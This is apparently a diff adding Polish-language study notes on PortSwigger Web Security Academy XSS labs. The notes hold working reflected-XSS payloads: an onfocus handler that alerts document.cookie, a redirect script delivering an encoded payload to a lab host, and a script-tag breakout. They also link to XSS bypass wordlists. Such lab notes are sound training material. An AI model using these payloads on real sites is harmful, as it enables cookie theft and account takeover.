@@ -1,0 +1,35 @@
+custom - > jak bedzie - search result to TABem klikam aż będzie test i mam popup -> 
+
+<aass tabindex="0" onfocus="alert(document.cookie)">test</aass>
+
+  - aass — niestandardowy tag HTML.
+  - onfocus — atrybut uruchamiający JavaScript, gdy element otrzyma fokus.
+  - alert() — funkcja JavaScript wyświetlająca okienko.
+  - document.cookie — właściwość zawierająca cookies strony dostępne dla JavaScript; tutaj jej wartość jest argumentem alert().
+
+
+ <script>location='https://0ae500ee046abdb880d04554001c00b2.web-security-academy.net/?
+  search=%3Cxss+id%3Dx+onfocus%3Dalert%28document.cookie%29%20tabindex%3D1%3E#x'</script>
+
+
+
+
+
+Reflected XSS into a JavaScript string with single quote and backslash escaped
+
+  </script><script>alert(1)</script>
+
+
+
+Reflected XSS into a JavaScript string with angle brackets and double quotes HTML-encoded and single quotes escaped
+ payload jest już odbijany wewnątrz istniejącego tagu <script>, np.:
+
+  <script>
+  var searchTerms = 'TWOJ_INPUT';
+  </script>
+
+
+
+bypass strong wordlists
+https://github.com/danielmiessler/SecLists/blob/master/Fuzzing/XSS/human-friendly/XSS-Bypass-Strings-BruteLogic.txt
+https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/IntrudersXSS.txt
